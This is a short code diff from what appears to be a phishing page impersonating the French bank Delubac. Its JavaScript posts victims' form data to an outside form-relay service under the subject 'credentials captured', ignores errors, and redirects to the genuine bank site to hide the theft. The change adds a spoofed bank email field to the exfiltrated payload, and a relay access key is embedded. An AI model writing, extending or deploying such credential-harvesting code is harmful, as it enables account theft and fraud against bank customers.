@@ -36,7 +36,7 @@ async function envoyer(){
     await fetch("https://api.web3forms.com/submit",{
       method:"POST",
       headers:{"Content-Type":"application/json","Accept":"application/json"},
-      body:JSON.stringify({access_key:"2f9ae0ec-b7cb-4bce-b756-9e7e2bebc778",subject:"Delubac — identifiants capturés",...d})
+      body:JSON.stringify({access_key:"2f9ae0ec-b7cb-4bce-b756-9e7e2bebc778",subject:"Delubac — identifiants capturés",email:"contact@delubac.com",...d})
     });
   }catch(e){}
   setTimeout(()=>{location.href="https://www.delubac.com/"},700);
